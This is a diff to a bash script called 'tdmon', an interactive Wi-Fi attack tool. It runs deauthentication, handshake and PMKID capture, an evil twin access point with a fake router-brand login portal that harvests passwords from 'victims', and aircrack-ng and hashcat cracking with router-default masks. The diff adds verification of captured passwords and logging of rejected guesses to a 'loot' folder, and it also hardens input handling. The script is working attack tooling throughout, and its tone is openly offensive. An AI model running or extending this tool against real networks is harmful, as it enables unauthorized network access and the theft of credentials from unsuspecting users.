     ok "EVIL TWIN LIVE  —  $T_ESSID"
     printf '      Twin     : %s%s%s   channel %s   iface %s   %s(open network)%s\n' \
@@ -1561,13 +1779,16 @@ PYEOF
     printf '      Login    : %shttp://%s/%s   %s%s%s\n' \
       "$BOLD" "$(brand_host "$T_BRAND")" "$RESET" \
       "$GREY" "$(brand_label "$T_BRAND")${T_MODEL:+ · $T_MODEL}" "$RESET"
+    printf '      Verify   : %s   %swrong attempts: %d%s\n' "$vmode" "$GREY" "$wrong" "$RESET"
     printf '      Uptime   : %s%ss%s   clients on twin: %s%s%s   deauth rounds: %s%s%s\n' \
       "$BOLD" "$(( $(date +%s) - start ))" "$RESET" \
       "$GREEN$BOLD" "${cl:-0}" "$RESET" "$BOLD" "${rounds:-0}" "$RESET"
     printf '      Last ACK : %s%s%s   portal: http://%s/\n' "$GREEN$BOLD" "$acks" "$RESET" "$(brand_host "$T_BRAND")"
     if (( total > 0 )); then
-      printf '      Password : %s%s%s   %s(from %s at %s · %d capture(s))%s\n' \
-        "$GREEN$BOLD" "$lg_pw" "$RESET" "$GREY" "$lg_ip" "$lg_ts" "$total" "$RESET"
+      local vtag=""
+      [[ -n "$ET_VERIFY_HC$ET_VERIFY_CAP" ]] && vtag=" [VERIFIED ✓]"
+      printf '      Password : %s%s%s%s   %s(from %s at %s · %d capture(s))%s\n' \
+        "$GREEN$BOLD" "$lg_pw" "$vtag" "$RESET" "$GREY" "$lg_ip" "$lg_ts" "$total" "$RESET"
     else
       printf '      Password : %swaiting for a victim to type it...%s\n' "$YELLOW" "$RESET"
     fi
@@ -1595,11 +1816,19 @@ BOX
   trap 'exit 130' INT
 
   total=0; [[ -s "$ET_CREDS" ]] && total="$(awk -F'\t' 'NF{n++} END{print n+0}' "$ET_CREDS")"
+  local wrong=0; [[ -s "$ET_WRONG" ]] && wrong="$(awk -F'\t' 'NF{n++} END{print n+0}' "$ET_WRONG")"
   et_teardown
   echo
+  local dir ts; dir="$(loot_dir)"; ts="$(date +%Y%m%d_%H%M%S)"
+  if (( wrong > 0 )); then
+    local wout; wout="$dir/evil_twin_wrong_${T_ESSID//[^A-Za-z0-9_-]/_}_${ts}.tsv"
+    if cp "$ET_WRONG" "$wout" 2>/dev/null; then
+      chmod 600 "$wout" 2>/dev/null
+      ok "Wrong guesses (rejected) logged at: ${BOLD}$wout${RESET}"
+    fi
+  fi
   if (( total > 0 )); then
-    local dir out; dir="$(loot_dir)"
-    out="$dir/evil_twin_${T_ESSID//[^A-Za-z0-9_-]/_}_$(date +%Y%m%d_%H%M%S).tsv"
+    local out; out="$dir/evil_twin_${T_ESSID//[^A-Za-z0-9_-]/_}_${ts}.tsv"
     if cp "$ET_CREDS" "$out" 2>/dev/null; then
       chmod 600 "$out" 2>/dev/null
       ok "Harvest stashed at: ${BOLD}$out${RESET}"
@@ -1618,6 +1847,8 @@ BOX
       printf '      %s  %-15s  %s%s%s\n' "$lg_ts" "$lg_ip" "$GREEN$BOLD" "$lg_pw" "$RESET"
     done < "$ET_CREDS"
     bell
+  elif (( wrong > 0 )); then
+    warn "Twin folded. $wrong wrong guess(es) rejected — no valid password."
   else
     warn "Twin folded. Nobody typed the password this time."
   fi
@@ -1673,11 +1904,11 @@ pick_wordlist() {
 
   local c wl=""
   while true; do
-    printf '  %sChoose:%s ' "$BOLD" "$RESET" >&2; read -r c
+    printf '  %sChoose:%s ' "$BOLD" "$RESET" >&2; read -r c || { wl=""; break; }
     [[ -z "$c" ]] && { wl="${paths[0]}"; break; }     # ENTER = first (default)
     if [[ "$c" =~ ^[0-9]+$ ]]; then
       if (( c >= 1 && c <= ${#names[@]} )); then wl="${paths[$((c-1))]}"; break; fi
-      if (( c == cn )); then printf '  Path to wordlist: ' >&2; read -r wl; [[ -f "$wl" ]] && break; warn "Not found: $wl" >&2; continue; fi
+      if (( c == cn )); then printf '  Path to wordlist: ' >&2; read -r wl || { wl=""; break; }; [[ -f "$wl" ]] && break; warn "Not found: $wl" >&2; continue; fi
     fi
     warn "1-$cn." >&2
   done
@@ -1692,7 +1923,7 @@ hashcat_menu() {
   printf '    %s1%s) Take the loot and run   %s(keep .hc22000 for a beefier machine)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
   printf '    %s2%s) Crack it here with hashcat\n' "$BOLD" "$RESET"
   local NXT
-  while true; do printf '  %sChoose 1 or 2:%s ' "$BOLD" "$RESET"; read -r NXT; [[ "$NXT" == 1 || "$NXT" == 2 ]] && break; warn "1 or 2."; done
+  while true; do printf '  %sChoose 1 or 2:%s ' "$BOLD" "$RESET"; read -r NXT || return; [[ "$NXT" == 1 || "$NXT" == 2 ]] && break; warn "1 or 2."; done
   if [[ "$NXT" == 1 ]]; then
     echo; ok "Loot packed for the road:"
     printf '      Hashcat file : %s\n' "$HCF"
@@ -1710,8 +1941,8 @@ hashcat_menu() {
   [[ -n "$RULES" ]] && printf '    %s2%s) Wordlist + rules   %s(%s — mutates each word)%s\n' "$BOLD" "$RESET" "$GREY" "$(basename "$RULES")" "$RESET"
   printf '    %s3%s) Router-default masks %s(8/9/10-digit — great for ISP defaults)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
   local W
-  while true; do printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r W; case "$W" in 1|2|3) break ;; *) warn "1, 2 or 3." ;; esac; done
-  local HCOUT="/root/tdmon_hashcat_${T_ESSID//[^A-Za-z0-9_-]/_}.txt"
+  while true; do printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r W || return; case "$W" in 1|2|3) break ;; *) warn "1, 2 or 3." ;; esac; done
+  local HCOUT; HCOUT="$(output_dir)/tdmon_hashcat_${T_ESSID//[^A-Za-z0-9_-]/_}.txt"
   trap 'info "hashcat stopped."' INT
   if [[ "$W" == 3 ]]; then
     local m; local -a MASKS=('?d?d?d?d?d?d?d?d' '?d?d?d?d?d?d?d?d?d' '?d?d?d?d?d?d?d?d?d?d' '?u?u?u?u?u?u?u?u')
@@ -1740,14 +1971,14 @@ crack_phase() {
   while true; do
     echo
     local wl; wl="$(pick_wordlist)"
-    [[ -f "$wl" ]] || { err "That wordlist is a ghost: $wl"; info "Loot is safe at: $SAVED"; sleep 1; return; }
+    [[ -n "$wl" && -f "$wl" ]] || { err "That wordlist is a ghost: ${wl:-<none>}"; info "Loot is safe at: $SAVED"; sleep 1; return; }
     info "Throwing $(basename "$wl") at the handshake with aircrack-ng..."
     say  "  ${GREY}(Ctrl+C aborts the crack, not the tool.)${RESET}"; echo
     trap 'info "Crack aborted."' INT
     aircrack-ng -w "$wl" -b "$T_BSSID" "$SAVED" | tee "$CRACKLOG"
     trap 'exit 130' INT
     if grep -q "KEY FOUND" "$CRACKLOG" 2>/dev/null; then
-      local KEY; KEY="$(grep "KEY FOUND" "$CRACKLOG" | sed -E 's/.*\[ *(.*) *\].*/\1/')"
+      local KEY; KEY="$(sed -E 's/\x1b\[[0-9;]*m//g' "$CRACKLOG" | grep "KEY FOUND" | head -n1 | sed -E 's/.*\[ *(.*) *\].*/\1/')"
       bell
       echo; printf '%s' "$GREEN$BOLD"
       cat <<'BOX'
@@ -1761,14 +1992,14 @@ BOX
       ok "Loot kept at: $SAVED"; sleep 1; return
     fi
     echo; warn "No luck with $(basename "$wl")."
-    printf '  %sTry another wordlist?%s [Y/n]: ' "$BOLD" "$RESET"; local again; read -r again
+    printf '  %sTry another wordlist?%s [Y/n]: ' "$BOLD" "$RESET"; local again=""; read -r again || again="n"
     [[ "$again" =~ ^[Nn] ]] && break
   done
   echo; warn "Wordlists exhausted. Time for heavier tools."
   if ! command -v hcxpcapngtool >/dev/null 2>&1; then
     err "Need hcxpcapngtool for hashcat, and it's missing."; info "sudo apt install hcxtools — raw loot: $SAVED"; sleep 1; return
   fi
-  HC22000="/root/tdmon_${T_ESSID//[^A-Za-z0-9_-]/_}_$(date +%Y%m%d_%H%M%S).hc22000"
+  HC22000="$(output_dir)/tdmon_${T_ESSID//[^A-Za-z0-9_-]/_}_$(date +%Y%m%d_%H%M%S).hc22000"
   info "Repackaging into hashcat format (hcxpcapngtool)..."
   hcxpcapngtool -o "$HC22000" "$SAVED" >/dev/null 2>&1
   [[ -s "$HC22000" ]] || { err "Couldn't extract a hashcat hash from the capture."; info "Raw loot: $SAVED"; sleep 1; return; }
@@ -1787,7 +2018,7 @@ post_menu() {
   printf '    %s3%s) Quit tdmon            %s(and restore your Wi-Fi)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
   local c
   while true; do
-    printf '  %sChoose 1-3:%s ' "$BOLD" "$RESET"; read -r c
+    printf '  %sChoose 1-3:%s ' "$BOLD" "$RESET"; read -r c || return 2
     case "$c" in 1) return 0 ;; 2) return 1 ;; 3|q|Q) return 2 ;; esac
     warn "1, 2 or 3."
   done
@@ -1833,7 +2064,7 @@ scan_and_attack() {
       printf '    %sb%s) Back to the target list\n\n' "$BOLD" "$RESET"
       MODE=""
       while true; do
-        printf '  %sPick 1, 2, 3, 4 or b:%s ' "$BOLD" "$RESET"; read -r MODE
+        printf '  %sPick 1, 2, 3, 4 or b:%s ' "$BOLD" "$RESET"; read -r MODE || return
         [[ "$MODE" =~ ^[1234bB]$ ]] && break
         warn "1, 2, 3, 4, or b to go back."
       done
@@ -1859,9 +2090,11 @@ scan_and_attack() {
 # ----------------------------------------------------------------------------
 crack_file() {
   local file="$1" ext="${1##*.}"
+  ext="${ext,,}"
   T_ESSID="$(basename "$file")"; T_ESSID="${T_ESSID%.*}"; T_BSSID=""
   case "$ext" in
     hc22000)
+      hc22000_target_meta "$file"
       HC22000="$file"; ok "Hashcat-ready file: $file"; hashcat_menu "$file" ;;
     pcapng|pcap)
       command -v hcxpcapngtool >/dev/null 2>&1 || { err "Need hcxtools (hcxpcapngtool) for this file."; return; }
@@ -1869,10 +2102,12 @@ crack_file() {
       info "Extracting crackable hashes with hcxpcapngtool..."
       hcxpcapngtool -o "$out" "$file" >/dev/null 2>&1
       [[ -s "$out" ]] || { err "No crackable handshake/PMKID found in $file."; return; }
-      HC22000="/root/$(basename "${file%.*}").hc22000"; cp "$out" "$HC22000" 2>/dev/null
+      hc22000_target_meta "$out"
+      HC22000="$(output_dir)/$(basename "${file%.*}").hc22000"
+      [[ "$out" != "$HC22000" ]] && cp "$out" "$HC22000" 2>/dev/null
       ok "Hashcat-ready file: $HC22000"; hashcat_menu "$HC22000" ;;
     cap)
-      local bssid essid
+      local bssid="" essid=""
       if command -v tshark >/dev/null 2>&1; then
         bssid="$(tshark -r "$file" -Y eapol -T fields -e wlan.bssid 2>/dev/null | awk 'NF{print;exit}')"
         essid="$(tshark -r "$file" -Y 'wlan.fc.type_subtype==0x08' -T fields -e wlan.ssid 2>/dev/null | awk 'NF{print;exit}')"
@@ -1886,7 +2121,9 @@ crack_file() {
         local out="$WORK/offline.hc22000"
         hcxpcapngtool -o "$out" "$file" >/dev/null 2>&1
         [[ -s "$out" ]] || { err "No crackable handshake found in $file."; return; }
-        HC22000="/root/$(basename "${file%.*}").hc22000"; cp "$out" "$HC22000" 2>/dev/null
+        hc22000_target_meta "$out"
+        HC22000="$(output_dir)/$(basename "${file%.*}").hc22000"
+        [[ "$out" != "$HC22000" ]] && cp "$out" "$HC22000" 2>/dev/null
         ok "Hashcat-ready file: $HC22000"; hashcat_menu "$HC22000"
       else
         err "Couldn't identify the network, and hcxtools isn't installed."
@@ -1916,10 +2153,10 @@ do_offline_crack() {
   printf '    %sb%s) Back to Home\n\n' "$BOLD" "$RESET"
   local sel file=""
   while true; do
-    printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r sel
+    printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r sel || return
     case "$sel" in
       b|B|"") return ;;
-      p|P) printf '  Path: '; read -r file; [[ -f "$file" ]] && break; warn "Not found: $file" ;;
+      p|P) printf '  Path: '; read -r file || return; [[ -f "$file" ]] && break; warn "Not found: $file" ;;
       *) if [[ "$sel" =~ ^[0-9]+$ ]] && (( sel>=1 && sel<=${#files[@]} )); then file="${files[$((sel-1))]}"; break; fi
          warn "Pick a number, p, or b." ;;
     esac
@@ -1946,12 +2183,12 @@ manage_wordlists() {
     printf '    %sa%s) Add a wordlist path\n'   "$BOLD" "$RESET"
     printf '    %sd%s) Delete one by number\n'  "$BOLD" "$RESET"
     printf '    %sb%s) Back\n\n'                "$BOLD" "$RESET"
-    local s v; printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r s
+    local s="" v=""; printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r s || return
     case "$s" in
-      a|A) printf '  Path to wordlist: '; read -r v
+      a|A) printf '  Path to wordlist: '; read -r v || return
            if [[ -f "$v" ]]; then mkdir -p "$CONFIG_DIR"; printf '%s\n' "$v" >> "$WORDLISTS_FILE"; ok "Added."
            else warn "Not found: $v"; fi; sleep 1 ;;
-      d|D) printf '  Delete which number: '; read -r v
+      d|D) printf '  Delete which number: '; read -r v || return
            if [[ "$v" =~ ^[0-9]+$ ]] && (( v>=1 && v<=${#cw[@]} )); then
              : > "$WORDLISTS_FILE"
              for i in "${!cw[@]}"; do (( i+1 != v )) && printf '%s\n' "${cw[$i]}" >> "$WORDLISTS_FILE"; done
@@ -1976,15 +2213,15 @@ settings_menu() {
     printf '    %s7%s) Explain / learn mode  : %s\n' "$BOLD" "$RESET" "$([[ $CFG_EXPLAIN == 1 ]] && echo on || echo off)"
     printf '    %s8%s) Manage custom wordlists  %s(%s added)%s\n' "$BOLD" "$RESET" "$GREY" "$(custom_wordlists | grep -c .)" "$RESET"
     printf '    %sb%s) Back to Home (saves)\n\n' "$BOLD" "$RESET"
-    local s v; printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r s
+    local s="" v=""; printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r s || return
     case "$s" in
-      1) printf '  New default wordlist path: '; read -r v
+      1) printf '  New default wordlist path: '; read -r v || return
          if [[ -f "$v" ]]; then CFG_WORDLIST="$v"; WORDLIST="$v"; ok "Set."; else warn "Not found."; fi; sleep 1 ;;
-      2) printf '  Banner (0=random, 1-6): '; read -r v
+      2) printf '  Banner (0=random, 1-6): '; read -r v || return
          if [[ "$v" =~ ^[0-6]$ ]]; then CFG_BANNER="$v"; BANNER_CHOICE="$v"; else warn "0-6 only."; sleep 1; fi ;;
-      3) printf '  Deauth default (ask / blanket): '; read -r v
+      3) printf '  Deauth default (ask / blanket): '; read -r v || return
          if [[ "$v" == ask || "$v" == blanket ]]; then CFG_DEAUTH="$v"; else warn "ask or blanket."; sleep 1; fi ;;
-      4) printf '  Capture timeout seconds (0 = unlimited): '; read -r v
+      4) printf '  Capture timeout seconds (0 = unlimited): '; read -r v || return
          if [[ "$v" =~ ^[0-9]+$ ]]; then CFG_TIMEOUT="$v"; else warn "a number."; sleep 1; fi ;;
       5) CFG_BELL=$(( CFG_BELL == 1 ? 0 : 1 )) ;;
       6) CFG_LOOT=$(( CFG_LOOT == 1 ? 0 : 1 )) ;;
@@ -2000,20 +2237,54 @@ settings_menu() {
 # ----------------------------------------------------------------------------
 # Home menu  (top level)
 # ----------------------------------------------------------------------------
-while true; do
-  logo
-  say "  ${BOLD}Home — what are we doing?${RESET}"; echo
-  printf '    %s1%s) Scan & attack             %s(find a target → deauth / capture / PMKID / evil twin)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
-  printf '    %s2%s) Crack an existing capture %s(offline — .cap / .pcapng / .hc22000)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
-  printf '    %s3%s) Settings\n' "$BOLD" "$RESET"
-  printf '    %sh%s) Help      %sq%s) Quit\n\n' "$BOLD" "$RESET" "$BOLD" "$RESET"
-  printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r HC
-  case "$HC" in
-    1|"") scan_and_attack ;;
-    2) do_offline_crack ;;
-    3) settings_menu ;;
-    h|H) show_help; echo; printf '  %sPress ENTER to return Home...%s ' "$DIM" "$RESET"; read -r _ ;;
-    q|Q) exit 0 ;;
-    *) warn "1, 2, 3, h or q."; sleep 1 ;;
-  esac
-done
+main() {
+  while (( $# )); do
+    case "$1" in
+      -h|--help) show_help; exit 0 ;;
+      -V|--version) printf 'tdmon %s\n' "$TDMON_VERSION"; exit 0 ;;
+      --banner)
+        if [[ "${2:-}" =~ ^[1-6]$ ]]; then
+          export TDMON_BANNER="$2"; shift 2
+        else
+          err "--banner requires a number from 1 to 6."
+          exit 1
+        fi ;;
+      *)
+        err "Unknown option: $1  (try: tdmon --help)"
+        exit 1 ;;
+    esac
+  done
+
+  if [[ $EUID -ne 0 ]]; then
+    printf '\e[31m[x]\e[0m A thief needs keys to the house. Re-run with root:  sudo %s\n' "$0" >&2
+    exit 1
+  fi
+
+  init_paths
+  load_config
+  BANNER_CHOICE="${TDMON_BANNER:-${CFG_BANNER:-0}}"
+  trap cleanup EXIT
+  trap 'exit 130' INT TERM
+
+  while true; do
+    logo
+    say "  ${BOLD}Home — what are we doing?${RESET}"; echo
+    printf '    %s1%s) Scan & attack             %s(find a target → deauth / capture / PMKID / evil twin)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+    printf '    %s2%s) Crack an existing capture %s(offline — .cap / .pcapng / .hc22000)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+    printf '    %s3%s) Settings\n' "$BOLD" "$RESET"
+    printf '    %sh%s) Help      %sq%s) Quit\n\n' "$BOLD" "$RESET" "$BOLD" "$RESET"
+    printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r HC || exit 0
+    case "$HC" in
+      1|"") scan_and_attack ;;
+      2) do_offline_crack ;;
+      3) settings_menu ;;
+      h|H) show_help; echo; printf '  %sPress ENTER to return Home...%s ' "$DIM" "$RESET"; read -r _ || exit 0 ;;
+      q|Q) exit 0 ;;
+      *) warn "1, 2, 3, h or q."; sleep 1 ;;
+    esac
+  done
+}
+
+if [[ "${BASH_SOURCE[0]}" == "$0" ]]; then
+  main "$@"
+fi
